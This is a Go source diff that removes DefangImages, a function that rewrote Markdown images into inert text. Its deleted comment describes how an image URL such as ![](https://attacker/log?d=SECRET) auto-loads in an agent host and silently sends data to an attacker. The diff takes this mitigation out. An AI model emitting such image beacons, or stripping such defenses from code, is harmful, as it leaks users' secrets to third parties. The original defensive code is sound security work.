@@ -5,7 +5,6 @@ package emit
 
 import (
 	"fmt"
-	"regexp"
 	"strings"
 
 	"github.com/JohannesKaufmann/html-to-markdown/v2/converter"
@@ -37,35 +36,6 @@ var mdConverter = converter.NewConverter(
 		),
 		literalText{}, capLinkTitles{}),
 )
-
-// mdImage matches a Markdown inline image: ![alt](url) with an optional title.
-var mdImage = regexp.MustCompile(`!\[([^\]]*)\]\(\s*([^)]*?)\s*\)`)
-
-// DefangImages rewrites Markdown image syntax into inert text. An agent host that
-// auto-renders Markdown will fetch an image URL on render, so an attacker-controlled
-// image (![](https://attacker/log?d=SECRET)) is a zero-click data-exfiltration
-// beacon. Converting images to plain text ([image: alt — url]) removes the auto-load
-// while preserving the alt text and URL for the model. Ordinary links are untouched.
-func DefangImages(md string) string {
-	return mdImage.ReplaceAllStringFunc(md, func(m string) string {
-		sub := mdImage.FindStringSubmatch(m)
-		alt := strings.TrimSpace(sub[1])
-		url := strings.TrimSpace(sub[2])
-		if i := strings.IndexAny(url, " \t"); i >= 0 { // drop a trailing "title"
-			url = strings.TrimSpace(url[:i])
-		}
-		switch {
-		case alt != "" && url != "":
-			return "[image: " + alt + " — " + url + "]"
-		case url != "":
-			return "[image: " + url + "]"
-		case alt != "":
-			return "[image: " + alt + "]"
-		default:
-			return "[image]"
-		}
-	})
-}
 
 // Markdown converts p.Article's sanitized content to Markdown and stores it in
 // p.Markdown. The article title, when present, is prepended as a top-level
